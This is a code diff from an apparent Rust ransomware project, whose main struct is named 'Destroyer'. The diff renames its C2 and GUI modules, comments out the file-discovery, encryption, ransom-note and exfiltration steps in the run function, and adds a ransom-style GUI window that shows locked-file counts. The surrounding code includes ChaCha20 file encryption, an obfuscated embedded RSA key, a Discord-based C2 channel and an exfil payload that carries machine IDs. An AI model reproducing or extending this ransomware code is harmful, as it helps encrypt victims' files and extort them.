@@ -1,21 +1,24 @@
 // #![windows_subsystem = "windows"]
-mod C2;
-mod GUI;
+mod c2;
+mod gui;
 mod Helper;
 
-use crate::C2::Channel;
-use crate::C2::c2_manager::ExfilPayload;
-use crate::C2::discord::DiscordChannel;
-use crate::C2::fallback::{self, Fallback};
+use crate::c2::Channel;
+use crate::c2::c2_manager::ExfilPayload;
+use crate::c2::discord::DiscordChannel;
+use crate::c2::fallback::{self, Fallback};
+use crate::gui::radio;
+use crate::gui::window::GUI_window;
+
 use chacha20::{
     cipher::{KeyIvInit, StreamCipher, StreamCipherSeek},
     ChaCha20,
 };
+use eframe::egui::Color32;
 use rand::RngExt;
 use sha2::{Digest, Sha256};
 use std::io::{Read, Seek, SeekFrom, Write};
 use std::path::{Path, PathBuf};
-use std::time::Duration;
 
 // the generated rust file in the build where the public obfuscated public key exist
 include!(concat!(env!("OUT_DIR"), "/rsa_pub.rs"));
@@ -122,43 +125,49 @@ impl Destroyer {
     }
 
     fn run(&mut self) {
-        if Destroyer::already_effected() {
-            std::process::exit(0);
-        }
+        // if Destroyer::already_effected() {
+        //     std::process::exit(0);
+        // }
 
         // Write the fallback FIRST, so if the process crashes mid-encryption
         // the machine_id + nonce are still recoverable.
-        {
-            let fb = Fallback::new(
-                Helper::files_io::fallback_file().unwrap_or_default(),
-                self.public_key,
-            );
-            if let Err(_) = fb.send(&self.exfil_payload) {
-                return;
-            }
-        }
+        // {
+        //     let fb = Fallback::new(
+        //         Helper::files_io::fallback_file().unwrap_or_default(),
+        //         self.public_key,
+        //     );
+        //     if let Err(_) = fb.send(&self.exfil_payload) {
+        //         return;
+        //     }
+        // }
 
-        let nonce = self.nonce_bytes();
+        // let nonce = self.nonce_bytes();
 
-        // Discover targets.
-        let roots = Helper::finder::collect_roots();
-        let mut targets: Vec<PathBuf> = Vec::new();
-        for root in &roots {
-            targets.extend(Helper::finder::walk_volume(
-                root,
-                self.white_list_extensions.clone(),
-            ));
-        }
+        // // Discover targets.
+        // let roots = Helper::finder::collect_roots();
+        // let mut targets: Vec<PathBuf> = Vec::new();
+        // for root in &roots {
+        //     targets.extend(Helper::finder::walk_volume(
+        //         root,
+        //         self.white_list_extensions.clone(),
+        //     ));
+        // }
 
-        // Encrypt each discovered file.
-        for file in targets {
-            self.encrypt(file, &nonce);
-        }
+        // // Encrypt each discovered file.
+        // for file in targets {
+        //     // self.encrypt(file, &nonce);
+        // }
 
-        if self.counter.files_locked >= 1 {
-            self.ransomeware_message_writer();
-            // self.send_to_c2();
-        }
+        // if self.counter.files_locked >= 1 {
+        //     self.ransomeware_message_writer();
+        //     // self.send_to_c2();
+        // }
+
+        GUI_window::new(
+            self.exfil_payload.machine_hardware_id.clone(),
+            Color32::from_rgb(255, 214, 34),
+        ).with_stats(self.counter.files_locked, self.counter.data_size).build_gui();
+
     }
 
     fn encrypt(&mut self, file: PathBuf, nonce: &[u8; 12]) {
@@ -277,7 +286,7 @@ fn apply_encryption(
 
     fn send_to_c2(&self) {
         let mut payload = self.exfil_payload.clone();
-        let mut c2 = C2::c2_manager::C2::new();
+        let mut c2 = c2::c2_manager::C2::new();
 
         // let mut discord_url = Helper::global_var::webhook_url();
 
@@ -307,4 +316,6 @@ fn main() {
     }
     let mut ransomeware = Destroyer::new(rsa_public_key(), ".destroyer".to_string());
     ransomeware.run();
+
+    std::thread::sleep(std::time::Duration::from_secs(5000));
 }
